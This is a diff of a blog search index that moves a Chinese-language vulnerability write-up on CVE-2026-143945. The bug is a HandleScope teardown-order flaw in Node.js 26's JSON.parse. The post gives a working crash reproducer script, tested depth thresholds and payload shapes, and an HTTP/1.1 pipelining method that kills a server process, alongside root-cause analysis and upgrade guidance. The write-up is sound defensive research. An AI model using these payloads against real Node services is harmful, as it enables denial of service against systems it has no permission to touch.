-<p>差异出在 handle scope 的恢复窗口上：Node 在每个事件循环回调外层都会套 scope，损坏状态不会跨过当前轮次。单发请求时， <code>catch</code>  之后  <code>res.end(...)</code>  申请的 handle 还没触及  <code>Extend()</code>  边界；等到下一个 tick 第一次触发  <code>Extend()</code>  时， <code>spare_</code>  会被重新登记回  <code>blocks_</code> ，状态便恢复正常。把第二发用  <code>setTimeout(..., 50)</code>  延后到下一轮执行，进程同样存活。要触发崩溃，需要在同一个 socket read 里通过 HTTP/1.1 pipelining 塞入两条请求，让第一发解析失败后，第二发在同一轮里把 handle 推到 1017 层附近触发  <code>Extend()</code> 。这也说明了为何公告指出 nginx 前置代理下无法达成 RCE：反代会拆分请求边界与时序，不过如果进程内部同轮还有其他足够深的 handle 分配，仍有崩溃风险。</p>
-<p><img data-src="/uploads/2026/12/1797983171158-gh9he-fig4_timeline.png?v=2" alt="图4：同一轮事件循环内才会点爆的时间窗口" /></p>
-<div class="note warning">
-<p><code>try &#123; JSON.parse(req.body) &#125; catch (e) &#123; res.status(400).end() &#125;</code>  挡不住这个漏洞。在  <code>SyntaxError</code>  抛出之前，HandleScope 链已经损坏； <code>catch</code>  只能接住 JS 异常，无法恢复 C++ 层的 handle 指针和 block 列表。唯一可靠的修复是升级到 26.15.1（或 27.0.0-alpha.0.4.0），并重启所有运行中的 26.x 进程与容器。</p>
-</div>
-<h2 id="排查与升级建议"><a class="anchor" href="#排查与升级建议">#</a> 排查与升级建议</h2>
-<p>先核对当前运行的 Node 和 V8 版本：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ node -v</span><br><span class="line">v26.15.0            <span class="comment"># &lt; 26.15.1 的 26.x 都在影响面内</span></span><br><span class="line">$ node -p <span class="string">&quot;process.versions.v8&quot;</span></span><br><span class="line">14.6.202.34-node.58  <span class="comment"># 修复版是 node.59</span></span><br></pre></td></tr></table></figure>
-<p>排查时还要留意三个常见误区：容器环境经常把栈调小（通过  <code>--stack-size</code>  或 ulimit），这会把无 reviver  <code>JSON.parse</code>  的阈值从 7145 层压到 2000 层左右，请求体只需 6 KB；带 3 参 reviver 的接口门槛甚至低到 1011 层；只返回  <code>404/400</code>  的接口只要在同一轮内继续做大量 handle 分配，同样可能崩溃，不要因为没有回显就以为不受影响。判断 payload 风险时，可以记住一个简单的规律：值为  <code>true</code> 、 <code>null</code>  或单字符字符串的嵌套层不占新 slot，数字、长字符串、 <code>[]</code>  和  <code>&#123;&#125;</code>  则每层占 1 个 handle slot，触及 1022 个 slot 的 block 边界时就会触发  <code>spare_</code>  复用。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>Node.js</tag>
-        <tag>CVE-2026-143945</tag>
-        <tag>V8</tag>
-        <tag>UAF</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>给证书 PEM 加一个错位的等号，node-forge 1.4.5 仍把它当作 CA</title>
     <url>/2026/12/29/node-forge-161164-misplaced-base64-equals-ca-true/</url>
     <content><![CDATA[<h2 id="一条本地链四个版本"><a class="anchor" href="#一条本地链四个版本">#</a> 一条本地链，四个版本</h2>
@@ -4858,6 +4778,86 @@
         <tag>证书校验</tag>
         <tag>CVE-2026-161164</tag>
         <tag>JavaScript</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>CVE-2026-143945 是怎么把 Node.js 26 JSON.parse 的 HandleScope 关反的</title>
+    <url>/2026/12/22/nodejs-26-jsonparse-cve-2026-143945-handle-scope-uaf/</url>
+    <content><![CDATA[<h2 id="漏洞背景与影响"><a class="anchor" href="#漏洞背景与影响">#</a> 漏洞背景与影响</h2>
+<p>12 月 17 日发布的 Node.js 26.15.1 修复了 CVE-2026-143945（CVSS 9.8）。官方公告写得很克制：一段深层嵌套的畸形 JSON 让  <code>JSON.parse()</code>  正常抛出  <code>SyntaxError</code> ，但 V8 内部状态已经损坏；同时注明演示 RCE 需要回显端点、精确匹配的官方二进制、以及中间没有 nginx 这三个前提。随后两天 GitHub 上冒出不少号称「RCE PoC」的仓库，有的说是 SlicedString OOB，有的直接贴 shellcode，基本都是拼凑内容。</p>
+<p>对照 V8 提交  <code>c00d450dc609</code> （Node PR #68338）和官方  <code>v26.15.0</code> 、 <code>v26.15.1</code>  的 linux-x64 二进制看完代码，实际情况比公告描述得更直接：<strong>根因在于  <code>std::vector</code>  正常的析构行为恰好把  <code>HandleScope</code>  的关闭顺序颠倒了。</strong> 顺带也测出了几组公开分析很少展开的边界：1022 槽的 handle block 如何决定触发深度、每层输入是否真正分配 handle、reviver 参数个数带来的阈值差异，以及必须落在同一事件循环轮次内的触发窗口。</p>
+<a id="more"></a>
+<h2 id="补丁改动用-raii-封装-cont_stack"><a class="anchor" href="#补丁改动用-raii-封装-cont_stack">#</a> 补丁改动：用 RAII 封装 cont_stack</h2>
+<p>V8 的 JSON 解析器有两套实现。浅层嵌套走递归版  <code>ParseJsonValueRecursive()</code> ；带上  <code>reviver</code> （需要记录 source 字符串）或递归深度接近栈上限时，才会切到迭代版  <code>ParseJsonValue()</code> 。迭代版用  <code>std::vector&lt;JsonContinuation&gt;</code>  作为 continuation 栈，<strong>每个  <code>JsonContinuation</code>  里都持有一个  <code>HandleScope</code> </strong>：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// deps/v8/src/json/json-parser.cc  (v26.15.0)</span></span><br><span class="line"><span class="built_in">std</span>::<span class="built_in">vector</span>&lt;JsonContinuation&gt; cont_stack;</span><br><span class="line">cont_stack.reserve(<span class="number">16</span>);</span><br><span class="line"><span class="function">JsonContinuation <span class="title">cont</span><span class="params">(isolate_, JsonContinuation::kReturn, <span class="number">0</span>)</span></span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 每遇到一个没结束的 [ 或 &#123; :</span></span><br><span class="line">cont_stack.emplace_back(<span class="built_in">std</span>::move(cont));     <span class="comment">// 老 scope 压进 vector</span></span><br><span class="line">cont = JsonContinuation(isolate_, JsonContinuation::kArrayElement,</span><br><span class="line">                        element_stack_.size()); <span class="comment">// 新 scope 打开</span></span><br><span class="line"></span><br><span class="line"><span class="comment">// 解析完一个数组、准备收尾时：</span></span><br><span class="line">value = BuildJsonArray(cont.index());</span><br><span class="line">EXPECT_RETURN_ON_ERROR(                        <span class="comment">// ← 这里直接 return 了</span></span><br><span class="line">    JsonToken::RBRACK,</span><br><span class="line">    MessageTemplate::kJsonParseExpectedCommaOrRBrack, &#123;&#125;);</span><br></pre></td></tr></table></figure>
+<p>宏定义一共三行：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="meta">#<span class="meta-keyword">define</span> EXPECT_RETURN_ON_ERROR(token, msg, ret) \</span></span><br><span class="line">  <span class="keyword">if</span> (V8_UNLIKELY(!Expect&lt;token&gt;(msg))) &#123;       \</span><br><span class="line">    <span class="keyword">return</span> ret;                                 \</span><br><span class="line">  &#125;</span><br></pre></td></tr></table></figure>
+<p><code>ParseJsonValue()</code>  里一共有 <strong>6 个</strong>这样的早退返回： <code>&#123;</code>  后期望属性名、属性名后期望冒号（两处）、逗号后期望下一个键、对象收尾期望  <code>&#125;</code> 、数组收尾期望  <code>]</code> 。它们全都直接  <code>return</code> ，不会提前清理  <code>cont_stack</code> 。</p>
+<p>同一个函数里的另一条错误路径（值位置遇到  <code>]</code> / <code>&#125;</code> / <code>:</code> / <code>,</code> /EOS）则特意写了手动回卷循环，注释也写得很清楚：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line">ReportUnexpectedCharacter(CurrentCharacter());</span><br><span class="line"><span class="comment">// Pop the continuation stack to correctly tear down handle scopes.</span></span><br><span class="line"><span class="keyword">while</span> (!cont_stack.empty()) &#123;</span><br><span class="line">  cont = <span class="built_in">std</span>::move(cont_stack.back());</span><br><span class="line">  cont_stack.pop_back();</span><br><span class="line">&#125;</span><br><span class="line"><span class="keyword">return</span> MaybeHandle&lt;Object&gt;();</span><br></pre></td></tr></table></figure>
+<p>可以看出，作者清楚  <code>HandleScope</code>  必须后开先关，只是漏掉了其他六个早退出口。补丁  <code>c00d450dc609</code> （ <code>[json] Encapsulate continuation stack in JsonContinuations</code> ，Fixed: 567483993）干脆把清理逻辑放进封装类的析构函数里：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 26.15.1 之后（节选）</span></span><br><span class="line">~JsonContinuations() &#123;</span><br><span class="line">  <span class="keyword">while</span> (!stack_.empty()) Pop();   <span class="comment">// 从最内层逐层弹出</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<h2 id="为什么-vector-正常析构会打乱-handlescope-顺序"><a class="anchor" href="#为什么-vector-正常析构会打乱-handlescope-顺序">#</a> 为什么 vector 正常析构会打乱 HandleScope 顺序</h2>
+<p>C++ 局部变量按声明逆序析构，函数提前  <code>return</code>  时会先析构后声明的变量。 <code>ParseJsonValue()</code>  里先声明了  <code>cont_stack</code> ，后声明了  <code>cont</code> ，于是最内层的  <code>cont</code>  先析构，顺序没问题；紧接着轮到  <code>cont_stack</code> ，问题出在  <code>std::vector</code>  析构元素的顺序上。</p>
+<p>Node.js 官方二进制链接的是 libstdc++，它的  <code>std::vector</code>  析构会按 0 到 n-1 的<strong>正序</strong>销毁元素。于是最早打开的最外层  <code>kReturn</code>  scope（ <code>cont_stack[0]</code> ）反而第一个被关掉。 <code>HandleScope</code>  关闭时（ <code>handles-inl.h</code> ）会做两件事：把  <code>next</code>  指针拨回打开之前的位置，并在  <code>limit</code>  变化时调用  <code>DeleteExtensions()</code>  回收 handle block。而单个 block 的容量是固定的：</p>
+<figure class="highlight cpp"><table><tr><td class="code"><pre><span class="line"><span class="comment">// deps/v8/src/api/api.h</span></span><br><span class="line"><span class="keyword">const</span> <span class="keyword">int</span> kHandleBlockSize = i::KB - <span class="number">2</span>;   <span class="comment">// 1022 个 slot，共 8176 B</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">void</span> <span class="title">HandleScopeImplementer::DeleteExtensions</span><span class="params">(internal::Address* prev_limit)</span> </span>&#123;</span><br><span class="line">  <span class="keyword">while</span> (!blocks_.empty()) &#123;</span><br><span class="line">    internal::Address* block_start = blocks_.back();</span><br><span class="line">    internal::Address* block_limit = block_start + kHandleBlockSize;</span><br><span class="line">    <span class="keyword">if</span> (block_start &lt; prev_limit &amp;&amp; prev_limit &lt;= block_limit) <span class="keyword">break</span>;  <span class="comment">// 命中「仍在用」</span></span><br><span class="line">    blocks_.pop_back();</span><br><span class="line">    <span class="keyword">if</span> (spare_ != <span class="literal">nullptr</span>) DeleteArray(spare_);</span><br><span class="line">    spare_ = block_start;                    <span class="comment">// 最后一个块留作 spare_</span></span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>正序关闭时， <code>prev_limit</code>  与  <code>blocks_</code>  里的块对不上号，循环会一直 pop 到  <code>blocks_</code>  为空。所有扩展 block 都被清掉，只留下一个存进  <code>spare_</code> ，而最外层 scope 仍指向第一块。同一轮事件循环里接下来的 handle 分配一旦撞上 block 边界， <code>HandleScope::Extend()</code>  看到  <code>blocks_-&gt;empty()</code> ，就会重新启用  <code>spare_</code>  并从 <strong>slot 0</strong> 开始发放，覆盖仍在使用的 handle。公告提到的崩溃现象就是这么产生的：第二发  <code>[16705,</code>  嵌套超过 1022 层后，新 handle 覆盖了解析器持有的  <code>object_constructor_</code> ，整数  <code>16705</code>  被当成函数指针调用。</p>
+<p><img data-src="/uploads/2026/12/1797983114502-7b82c-fig1_mechanism.png?v=2" alt="图1：根因与 HandleScope 生命周期示意" /></p>
+<p>补丁版里  <code>JsonContinuations</code>  析构时会执行  <code>while (!stack_.empty()) Pop();</code> ，保证所有早退出口都按 LIFO 顺序关闭。同样的 payload 在 26.15.1 上 5 项测试全部存活。</p>
+<h2 id="最小复现与三组实测阈值"><a class="anchor" href="#最小复现与三组实测阈值">#</a> 最小复现与三组实测阈值</h2>
+<p>测试环境使用官方预编译二进制： <code>node-v26.15.0-linux-x64</code> （V8 14.6.202.34-node.58）和  <code>node-v26.15.1-linux-x64</code> （V8 14.6.202.34-node.59）。下面这 20 行 JS 不依赖公开 PoC，也不用起 HTTP 服务，直接触发「早退损坏 + 同轮二次解析」：</p>
+<figure class="highlight js"><table><tr><td class="code"><pre><span class="line"><span class="comment">// repro.js — node repro.js &lt;mode&gt; &lt;d1&gt; &lt;d2&gt;</span></span><br><span class="line"><span class="keyword">const</span> mode = process.argv[<span class="number">2</span>] || <span class="string">&quot;plain&quot;</span>;</span><br><span class="line"><span class="keyword">const</span> d1 = <span class="built_in">parseInt</span>(process.argv[<span class="number">3</span>] || <span class="string">&quot;8000&quot;</span>, <span class="number">10</span>);</span><br><span class="line"><span class="keyword">const</span> d2 = <span class="built_in">parseInt</span>(process.argv[<span class="number">4</span>] || <span class="string">&quot;1200&quot;</span>, <span class="number">10</span>);</span><br><span class="line"><span class="keyword">const</span> rev = mode === <span class="string">&quot;reviver3&quot;</span> ? <span class="function">(<span class="params">k, v, ctx</span>) =&gt;</span> v : <span class="literal">undefined</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 第一发：&#x27;[1,&#x27; 重复 d1 次再给个 1 → 最内层数组在 Expect&lt;RBRACK&gt; 遇到 EOS 早退</span></span><br><span class="line"><span class="keyword">const</span> p1 = <span class="string">&quot;[1,&quot;</span>.repeat(d1) + <span class="string">&quot;1&quot;</span>;</span><br><span class="line"><span class="keyword">try</span> &#123; rev ? <span class="built_in">JSON</span>.parse(p1, rev) : <span class="built_in">JSON</span>.parse(p1); &#125; <span class="keyword">catch</span> (e) &#123; <span class="comment">/* catch 救不了 */</span> &#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 第二发：同一轮事件循环里把 handle 推向 Extend()</span></span><br><span class="line"><span class="keyword">const</span> p2 = <span class="string">&quot;[16705,&quot;</span>.repeat(d2) + <span class="string">&quot;&#123;&#125;&quot;</span> + <span class="string">&quot;]&quot;</span>.repeat(d2);</span><br><span class="line"><span class="built_in">JSON</span>.parse(p2);</span><br><span class="line"><span class="built_in">console</span>.log(<span class="string">&quot;SURVIVED&quot;</span>);</span><br></pre></td></tr></table></figure>
+<p>运行结果如下：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ node-v26.15.0-linux-x64/bin/node repro.js plain 8000 1200</span><br><span class="line">Segmentation fault (core dumped)</span><br><span class="line">$ <span class="built_in">echo</span> $?</span><br><span class="line">139</span><br><span class="line">$ node-v26.15.1-linux-x64/bin/node repro.js plain 8000 1200</span><br><span class="line">SURVIVED</span><br><span class="line">$ <span class="built_in">echo</span> $?</span><br><span class="line">0</span><br></pre></td></tr></table></figure>
+<p><strong>阈值一：d2（第二发深度）为 1022，与  <code>kHandleBlockSize</code>  一致。</strong> 固定 d1=8000，对 d2 做二分测试：1021 存活，1022 开始 SIGSEGV（复跑 3 次结果相同）。每多一层多占一个 handle slot，填满 1022 个 slot 才会触发  <code>Extend()</code>  去复用  <code>spare_</code> ，数字和源码常量严丝合缝。</p>
+<p><strong>阈值二：d1（第一发深度）随  <code>--stack-size</code>  线性变化。</strong> 不带 reviver 的  <code>JSON.parse</code>  先走递归解析器，直到  <code>StackLimitCheck</code>  触发栈溢出才切进迭代版。默认 984 KB 栈下测得 7144 存活、7145 崩溃；调小 V8 栈空间后，门槛会明显下降：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">--stack-size    触发阈值（&#x27;[1,&#x27;×N + &#x27;1&#x27;，d2=1200）    请求体大小</span><br><span class="line">200 KB          2035                                   6.1 KB</span><br><span class="line">400 KB          3057</span><br><span class="line">600 KB          5101</span><br><span class="line">800 KB          6123</span><br><span class="line">984 KB（默认）  7145                                   21.4 KB</span><br><span class="line">1400 KB         10211</span><br></pre></td></tr></table></figure>
+<p>相邻档位的差值都是 1022 的整数倍（+1022 / +2044 / +1022 / +1022 / +3066），符合「递归上限叠加单个 1022 层 handle block」的预期。</p>
+<p><img data-src="/uploads/2026/12/1797983132624-lapfb-fig2_stacksize.png?v=2" alt="图2：--stack-size 与触发深度曲线" /></p>
+<p><strong>阈值三：6 个早退点全部 5/5 崩溃，两条显式清理路径 0/5 崩溃。</strong> 以  <code>'[1,'×8000</code>  为前缀把内层片段送入迭代解析器，逐一测试 6 个  <code>EXPECT_RETURN_ON_ERROR</code>  出口，并拿「值位置遇到  <code>]</code> /EOS」这两条带显式  <code>while</code>  清理的路径作对照：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">26.15.0 上用 &#x27;[1,&#x27;×8000 + 片段，catch 后紧跟 &#x27;[16705,&#x27;×1200+&#x27;&#123;&#125;&#x27;   (每格 5 次)</span><br><span class="line">A &#123;1:2&#125;              → Expect&lt;STRING&gt;            5/5 SIGSEGV</span><br><span class="line">B &#123;&quot;a&quot; 1&#125;            → Expect&lt;COLON&gt;             5/5 SIGSEGV</span><br><span class="line">C &#123;&quot;a&quot;:1,2:3&#125;        → comma 后 Expect&lt;STRING&gt;   5/5 SIGSEGV</span><br><span class="line">D &#123;&quot;a&quot;:1,&quot;b&quot; 2&#125;      → 键后 Expect&lt;COLON&gt;        5/5 SIGSEGV</span><br><span class="line">E &#123;&quot;a&quot;:1 &quot;b&quot;:2&#125;      → BuildJsonObject 后 Expect&lt;RBRACE&gt;  5/5</span><br><span class="line">F [1 2]              → BuildJsonArray 后 Expect&lt;RBRACK&gt;   5/5</span><br><span class="line">I &#x27;[1,&#x27;×N + &#x27;1&#x27;      → Expect&lt;RBRACK&gt; 遇 EOS     5/5</span><br><span class="line">G [1,]               → 值位置遇 RBRACK（显式清理） 0/5 存活</span><br><span class="line">H &#123;&quot;a&quot;:              → 值位置遇 EOS  （显式清理） 0/5 存活</span><br><span class="line">26.15.1 &#123;1:2&#125; / [1 2] / EOS 三种错法                 0/3 存活</span><br></pre></td></tr></table></figure>
+<p><img data-src="/uploads/2026/12/1797983153134-4twzg-fig3_matrix.png?v=2" alt="图3：6 个早退点与 handle 计数矩阵" /></p>
+<p>实测还发现一个容易忽略的前提：并非任意深层畸形 JSON 都能触发。纯  <code>[</code>  嵌套 15000 层（最内层  <code>[1 2]</code> ）不会崩溃，因为这些层没有留下新的 handle， <code>prev_next</code>  全部相等，析构顺序就没有区别。真正起作用的是<strong>该层是否分配了新的 handle slot</strong>。</p>
+<h2 id="四个容易忽略的触发细节"><a class="anchor" href="#四个容易忽略的触发细节">#</a> 四个容易忽略的触发细节</h2>
+<ol>
+<li>
+<p><strong>只有真正分配了 handle 的层才会计数。</strong> 用 3 参 reviver 走迭代解析器测  <code>'[1,'×N+'1'</code> ，结果是 979 存活、980 崩溃（初始已占用 42 个 slot，1022−42=980）。在前面加上 500 层或 2000 层  <code>'[true,'</code> ，阈值依然是 980；换成 500 层  <code>'[1,'</code> ，阈值则降到 480。横向对比 8000 层不同元素也能印证这一点： <code>[1,</code> 、 <code>[0,</code> 、 <code>[1.5,</code> 、 <code>[&#123;&#125; ,</code> 、 <code>[[] ,</code> 、 <code>[&quot;abcdefgh&quot;,</code>  全部 5/5 崩溃； <code>[true,</code> 、 <code>[null,</code> 、 <code>[&quot;a&quot;,</code>  全部存活。原因很直接： <code>true</code>  和  <code>null</code>  复用只读 root handle，单字符 string 命中单字符缓存，都不会新开 slot，对析构错序没有贡献。</p>
+</li>
+<li>
+<p><strong>reviver 的形参个数会大幅拉开阈值，且 2 参 reviver 只在冷启动时踩坑。</strong> 源码里  <code>collect_source_strings = IsCallable(*reviver)</code> ，但只有 3 参 reviver 会持续走记录 source 的迭代解析器。实测  <code>function rv(k,v,ctx)&#123;return v&#125;</code>  在  <code>[1 2]</code>  错法下是 1010 层存活、1011 层 SIGSEGV，远低于默认栈门槛 7145。换成 2 参  <code>function rv2(k,v)&#123;return v&#125;</code> ，冷态下 1500 层仍会返回 139；但先用一次小调用  <code>JSON.parse(&quot;[1]&quot;, rv2)</code>  预热后，同样的 1500 层就能正常存活。查看  <code>json-parser.cc</code>  末尾可知，V8 给 SFI 记下形参个数后， <code>CanOnlyAccessFixedFormalParameters() &amp;&amp; internal_formal_parameter_count_without_receiver() &lt; 3</code>  成立， <code>collect_source_strings</code>  被重置为  <code>false</code> ，解析退回了递归版本。公开资料里提到的「600 层就崩」对应的是 3 参 reviver 的最坏情形；线上常见的 2 参 reviver 在首次调用之后就不再走这条路径。</p>
+</li>
+<li>
+<p><strong>扫描阶段的语法错误也会落回早退分支。</strong> 除了 6 个显式  <code>Expect</code>  点，在  <code>[1,</code> ×8000 后面接  <code>&quot;\q&quot;</code> 、 <code>01</code> 、 <code>1e</code> 、 <code>tru</code>  或未闭合字符串这类先由扫描器报错的输入同样 5/5 崩溃。扫描器报错后 cursor 被推到末尾，紧接着的  <code>Expect&lt;RBRACK&gt;</code>  撞上 EOS，还是走到了直接  <code>return</code>  的出口。只有值位置遇到  <code>]</code> / <code>&#125;</code> / <code>:</code> / <code>,</code>  这四种会执行显式  <code>while</code>  清理的路径才是安全的。</p>
+</li>
+<li>
+<p><strong>触发深度随具体 build 变化。</strong>  <code>v25.9.0</code> （V8 14.1）测了 5 次全部存活； <code>v26.0.0</code> （V8 14.6.202.33-node.19）用相同 payload 要到 8167 层才崩溃，而  <code>v26.15.0</code>  是 7145 层； <code>v26.15.1</code>  全部存活。因此不能拿某个 PoC 写死的嵌套深度作为通用判断依据。至于 27 的 alpha 线，公告称 ≤27.0.0-alpha.0.3.0 受影响、0.4.0 已修复；由于测试环境 glibc 较旧、缺少  <code>GLIBCXX_3.4.29</code> ，未做实机验证，以官方公告为准。</p>
+</li>
+</ol>
+<div class="note info">
+<p>把几个阈值放在一起看非常自洽： <code>kHandleBlockSize = KB - 2 = 1022</code> ；d2 边界 1021→1022 正好是 1022；3 参 reviver 路径阈值 980 = 1022 − 42； <code>--stack-size</code>  各档差值也都是 1022 的整数倍。一个常量能同时解释四组实测数据，比单纯跑出「20/20」更有说服力。</p>
+</div>
+<h2 id="http-场景下的三种请求对照"><a class="anchor" href="#http-场景下的三种请求对照">#</a> HTTP 场景下的三种请求对照</h2>
+<p>把复现套进一个最基础的  <code>node:http</code>  echo 服务：在  <code>req.on('end')</code>  里调用  <code>JSON.parse(body)</code> ，成功则  <code>JSON.stringify</code>  返回 200， <code>catch</code>  里返回 400。三种发包方式的结果差异很明显：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">                         26.15.0                     26.15.1</span><br><span class="line">单发畸形请求              400 Bad Request，进程存活     400，存活</span><br><span class="line">两条独立连接分别发        400 + 200，进程存活           400 + 200，存活</span><br><span class="line">同一连接 HTTP/1.1 流水线  10/10 SIGSEGV，客户端先收到 400  5/5 存活</span><br></pre></td></tr></table></figure>
+<p>差异出在 handle scope 的恢复窗口上：Node 在每个事件循环回调外层都会套 scope，损坏状态不会跨过当前轮次。单发请求时， <code>catch</code>  之后  <code>res.end(...)</code>  申请的 handle 还没触及  <code>Extend()</code>  边界；等到下一个 tick 第一次触发  <code>Extend()</code>  时， <code>spare_</code>  会被重新登记回  <code>blocks_</code> ，状态便恢复正常。把第二发用  <code>setTimeout(..., 50)</code>  延后到下一轮执行，进程同样存活。要触发崩溃，需要在同一个 socket read 里通过 HTTP/1.1 pipelining 塞入两条请求，让第一发解析失败后，第二发在同一轮里把 handle 推到 1017 层附近触发  <code>Extend()</code> 。这也说明了为何公告指出 nginx 前置代理下无法达成 RCE：反代会拆分请求边界与时序，不过如果进程内部同轮还有其他足够深的 handle 分配，仍有崩溃风险。</p>
+<p><img data-src="/uploads/2026/12/1797983171158-gh9he-fig4_timeline.png?v=2" alt="图4：同一轮事件循环内才会点爆的时间窗口" /></p>
+<div class="note warning">
+<p><code>try &#123; JSON.parse(req.body) &#125; catch (e) &#123; res.status(400).end() &#125;</code>  挡不住这个漏洞。在  <code>SyntaxError</code>  抛出之前，HandleScope 链已经损坏； <code>catch</code>  只能接住 JS 异常，无法恢复 C++ 层的 handle 指针和 block 列表。唯一可靠的修复是升级到 26.15.1（或 27.0.0-alpha.0.4.0），并重启所有运行中的 26.x 进程与容器。</p>
+</div>
+<h2 id="排查与升级建议"><a class="anchor" href="#排查与升级建议">#</a> 排查与升级建议</h2>
+<p>先核对当前运行的 Node 和 V8 版本：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ node -v</span><br><span class="line">v26.15.0            <span class="comment"># &lt; 26.15.1 的 26.x 都在影响面内</span></span><br><span class="line">$ node -p <span class="string">&quot;process.versions.v8&quot;</span></span><br><span class="line">14.6.202.34-node.58  <span class="comment"># 修复版是 node.59</span></span><br></pre></td></tr></table></figure>
+<p>排查时还要留意三个常见误区：容器环境经常把栈调小（通过  <code>--stack-size</code>  或 ulimit），这会把无 reviver  <code>JSON.parse</code>  的阈值从 7145 层压到 2000 层左右，请求体只需 6 KB；带 3 参 reviver 的接口门槛甚至低到 1011 层；只返回  <code>404/400</code>  的接口只要在同一轮内继续做大量 handle 分配，同样可能崩溃，不要因为没有回显就以为不受影响。判断 payload 风险时，可以记住一个简单的规律：值为  <code>true</code> 、 <code>null</code>  或单字符字符串的嵌套层不占新 slot，数字、长字符串、 <code>[]</code>  和  <code>&#123;&#125;</code>  则每层占 1 个 handle slot，触及 1022 个 slot 的 block 边界时就会触发  <code>spare_</code>  复用。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>Node.js</tag>
+        <tag>CVE-2026-143945</tag>
+        <tag>V8</tag>
+        <tag>UAF</tag>
       </tags>
   </entry>
   <entry>
